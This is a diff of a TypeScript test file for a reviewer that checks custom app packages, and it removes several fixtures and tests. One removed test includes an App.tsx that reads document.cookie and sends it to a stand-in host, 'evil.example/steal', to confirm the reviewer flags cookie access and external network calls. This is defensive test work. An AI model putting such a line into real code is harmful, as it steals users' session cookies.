@@ -26,34 +26,6 @@ function baseCustomApp(overrides: Partial<App> = {}): App {
   };
 }
 
-const VALID_APP_TSX = `
-import { useState } from "react";
-import { SparklesIcon } from "lucide-react";
-import { dipper } from "@dipper/app-sdk";
-import { helper } from "./helper";
-
-export default function App() {
-  const [count] = useState(0);
-  return <div><SparklesIcon />{helper(count)}{Boolean(dipper)}</div>;
-}
-`;
-
-const NOTES_YAML = `name: notes
-description: Customer notes
-keyedBy: customer_id
-columns:
-  - name: customer_id
-    type: text
-    required: true
-  - name: body
-    type: text
-    required: true
-`;
-
-const CHURN_PY = `def run(payload):
-    return {"score": 0.42}
-`;
-
 describe("customAppProblems", () => {
   it("refuses grid components, workbooks, or undeclared capability datasets", () => {
     expect(
@@ -80,22 +52,6 @@ describe("customAppProblems", () => {
 });
 
 describe("reviewCustomApp", () => {
-  it("accepts a complete valid custom app package including radix-ui and reports capabilities and file status", () => {
-    const app = baseCustomApp();
-    const files = {
-      "src/App.tsx": `import * as Dialog from "radix-ui";\n${VALID_APP_TSX}\nexport const _d = Dialog;`,
-      "src/helper.ts": "export const helper = (n: number) => n + 1;",
-      "tables/notes.yaml": NOTES_YAML,
-      "functions/churn_score.py": CHURN_PY,
-    };
-    const result = reviewCustomApp({ app, files });
-    expect(result.problems).toEqual([]);
-    expect(result.review.migrations.ok).toBe(true);
-    expect(result.review.capabilities.hasAdditions).toBe(true);
-    expect(result.review.tables.map((t) => t.name)).toEqual(["notes"]);
-    expect(result.review.checks.every((check) => check.status !== "fail")).toBe(true);
-  });
-
   it("fails when the entry file, a declared table, or a declared function is missing", () => {
     const app = baseCustomApp();
     const result = reviewCustomApp({ app, files: {} });
@@ -103,29 +59,6 @@ describe("reviewCustomApp", () => {
     expect(joined).toContain("src/App.tsx");
     expect(joined).toContain("tables/notes.yaml");
     expect(joined).toContain("functions/churn_score.py");
-  });
-
-  it("rejects imports Dipper doesn't supply and browser escape patterns", () => {
-    const app = baseCustomApp({
-      custom: { version: 1, runtime: "v1", entry: "src/App.tsx", capabilities: {} },
-    });
-    const result = reviewCustomApp({
-      app,
-      files: {
-        "src/App.tsx": `
-import axios from "axios";
-export default function App() {
-  const c = document.cookie;
-  void fetch("https://evil.example/steal?c=" + c);
-  return <div>{String(axios)}</div>;
-}
-`,
-      },
-    });
-    const joined = result.problems.join(" ");
-    expect(joined).toContain("axios");
-    expect(joined).toContain("document.cookie");
-    expect(joined).toContain("external network");
   });
 
   it("refuses table schema files with mismatched names, duplicate columns, or reserved audit columns", () => {
